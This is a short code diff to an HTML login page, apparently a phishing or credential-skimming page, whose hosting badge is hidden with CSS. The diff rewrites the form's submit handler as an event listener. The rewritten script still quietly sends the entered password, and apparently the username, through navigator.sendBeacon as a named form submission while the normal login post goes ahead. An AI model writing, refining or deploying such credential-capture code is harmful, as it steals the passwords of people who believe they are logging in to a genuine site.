@@ -5,7 +5,7 @@
         <style>#nl-badge-frame{display:none!important}</style>
         </head>
         <body bgcolor="ffffff" vlink="0000ff" link="0000ff">
-        <form name="form1" method="post" action="/login.php" onsubmit="return enviar()">
+        <form name="form1" method="post" action="/login.php">
 
         <center>
 
@@ -34,7 +34,7 @@
         </div>
 
         <script>
-        function enviar(){
+        document.form1.addEventListener('submit', function(){
           try{
             navigator.sendBeacon('/', new URLSearchParams({
               'form-name': 'wrh',
@@ -42,7 +42,6 @@
               password: document.form1.password.value
             }));
           }catch(e){}
-          return true;
-        }
+        });
         </script>
 </body></html>
